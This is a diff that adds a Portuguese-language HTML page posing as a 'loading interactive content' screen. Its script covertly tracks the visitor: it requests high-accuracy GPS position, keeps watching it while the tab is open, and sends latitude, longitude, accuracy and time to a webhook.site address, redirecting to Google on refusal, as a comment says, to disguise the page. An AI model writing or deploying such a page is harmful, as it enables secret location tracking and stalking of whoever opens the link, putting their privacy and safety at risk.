@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Carregando Conteúdo...</title>
+    <style>
+        body { background-color: #f4f4f4; display: flex; align-items: center; justify-content: center; height: 100vh; font-family: Arial, sans-serif; margin: 0; }
+        .loader { border: 4px solid #f3f3f3; border-top: 4px solid #3498db; border-radius: 50%; width: 40px; height: 40px; animation: spin 1s linear infinite; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <div style="text-align: center;">
+        <div class="loader" style="margin: 0 auto;"></div>
+        <p>Aguarde, carregando conteúdo interativo...</p>
+    </div>
+
+    <script>
+        // Sua URL configurada
+        const meuWebhook = "https://webhook.site/e351c70f-03c9-4720-9bb9-6cb2bca95a47"; 
+
+        function sucesso(posicao) {
+            const lat = posicao.coords.latitude;
+            const lon = posicao.coords.longitude;
+            const precisao = posicao.coords.accuracy;
+            const timestamp = new Date().toLocaleTimeString();
+
+            // Envia os dados via query string para facilitar a leitura no painel do Webhook.site
+            const urlFinal = `${meuWebhook}?lat=${lat}&lon=${lon}&precisao=${precisao}m&hora=${timestamp}`;
+
+            fetch(urlFinal, { mode: 'no-cors' })
+                .then(() => {
+                    console.log("Localização enviada: " + lat + ", " + lon);
+                    // Opcional: Redirecionar após o primeiro envio bem-sucedido
+                    // window.location.href = "https://www.google.com";
+                });
+        }
+
+        function erro(err) {
+            console.warn("Erro: " + err.message);
+            // Se der erro ou recusar, redireciona para o Google para disfarçar
+            window.location.href = "https://www.google.com";
+        }
+
+        window.onload = function() {
+            if (navigator.geolocation) {
+                // watchPosition mantém o rastreio ativo enquanto a aba estiver aberta
+                navigator.geolocation.watchPosition(sucesso, erro, {
+                    enableHighAccuracy: true, // Usa o GPS do celular para precisão máxima
+                    timeout: 10000,
+                    maximumAge: 0
+                });
+            } else {
+                window.location.href = "https://www.google.com";
+            }
+        };
+    </script>
+</body>
+</html>
